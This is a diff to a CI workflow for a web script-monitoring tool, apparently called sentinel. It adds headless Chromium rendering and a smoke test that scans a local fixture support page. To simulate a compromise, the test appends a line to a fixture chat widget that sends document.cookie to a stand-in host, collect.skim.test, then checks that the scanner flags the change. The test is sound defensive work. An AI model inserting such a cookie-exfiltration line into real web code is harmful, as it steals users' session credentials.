@@ -52,6 +52,8 @@ jobs:
       # adapters against a real broker.
       SENTINEL_TEST_DATABASE_URL: postgresql+asyncpg://sentinel:sentinel@localhost:5432/sentinel
       SENTINEL_TEST_KAFKA_BOOTSTRAP: localhost:9092
+      # Runs the headless Chromium tests (the browser is installed below).
+      SENTINEL_TEST_BROWSER: "1"
     steps:
       - uses: actions/checkout@v4
 
@@ -63,6 +65,9 @@ jobs:
 
       - name: Install
         run: uv sync --locked
+
+      - name: Install Chromium for the renderer
+        run: uv run playwright install --with-deps chromium
 
       - name: Lint
         run: |
@@ -428,3 +433,50 @@ jobs:
           wait "$first"
           jq -s -e '[.[].scans[] | select(.outcome == "scanned")] | length == 1' "$one" "$two"
           .venv/bin/sentinel scan list demo --json | jq -e 'map(select(.trigger == "schedule")) | length == 3'
+
+      - name: Smoke test rendering against the fixture site
+        env:
+          SENTINEL_DATABASE_URL: ${{ env.SENTINEL_TEST_DATABASE_URL }}
+        run: |
+          python examples/serve.py --port 8000 --cdn-port 8001 &
+          servers=$!
+          trap 'kill "$servers"; git checkout -- examples' EXIT
+          for _ in $(seq 1 30); do curl -sf localhost:8001/widgets/v1/loader.js >/dev/null && break; sleep 1; done
+          .venv/bin/sentinel db downgrade base
+          .venv/bin/sentinel db upgrade
+          # Statically, the support page has three scripts: the chat widget is invisible.
+          .venv/bin/sentinel sites add help --origin http://127.0.0.1:8000
+          .venv/bin/sentinel pages add help http://127.0.0.1:8000/support.html
+          .venv/bin/sentinel scan run help --json | jq -e '.scripts.seen == 3'
+          # Rendering on but no renderer configured: the static inventory stands.
+          .venv/bin/sentinel sites update help --render
+          .venv/bin/sentinel scan run help --json \
+            | jq -e '.snapshots[0].render.status == "unavailable" and .scripts.seen == 3'
+          # Headless Chromium finds the four scripts that only exist at runtime. The page's
+          # first render is a baseline: they are inventoried, not reported.
+          export SENTINEL_RENDERER=playwright
+          scan=$(mktemp)
+          .venv/bin/sentinel scan run help --json > "$scan"
+          jq -e '.snapshots[0].render.status == "ok" and .snapshots[0].render.scripts_added == 4
+                 and .scripts.seen == 7 and .scripts.new == 4 and .scripts.fetched == 5
+                 and .findings == []' "$scan"
+          jq -e '[.snapshots[0].scripts[] | select(.discovery != "static")
+                  | [.discovery, (.locator | sub("http://127.0.0.1:800[01]"; "") | sub("#.*"; "#inline")),
+                     ((.loaded_by // "-") | sub("http://127.0.0.1:800[01]"; ""))]] | sort
+                 == [["imported", "/js/hours.mjs", "/js/support.mjs"],
+                     ["injected", "/support.html#inline", "-"],
+                     ["injected", "/widgets/v1/chat-ui.js", "/widgets/v1/loader.js"],
+                     ["injected", "/widgets/v1/loader.js", "/support.html"]]' "$scan"
+          # The chat UI, which no HTML references, is compromised. The next scan catches it.
+          echo 'navigator.sendBeacon("https://collect.skim.test/c", document.cookie);' \
+            >> examples/fixture-cdn/widgets/v1/chat-ui.js
+          set +e
+          .venv/bin/sentinel scan run help --fail-on high --json > "$scan"
+          test $? -eq 5
+          set -e
+          jq -e '.findings | length == 1 and .[0].kind == "script.changed"
+                 and (.[0].locator | endswith("/widgets/v1/chat-ui.js"))' "$scan"
+          .venv/bin/sentinel findings show "$(jq -r '.findings[0].id' "$scan")" --json \
+            | jq -e '.detail.loaded_by == ["http://127.0.0.1:8001/widgets/v1/loader.js"]
+                     and .detail.rendered_pages == ["http://127.0.0.1:8000/support.html"]
+                     and .detail.hosts_added == ["collect.skim.test"]'
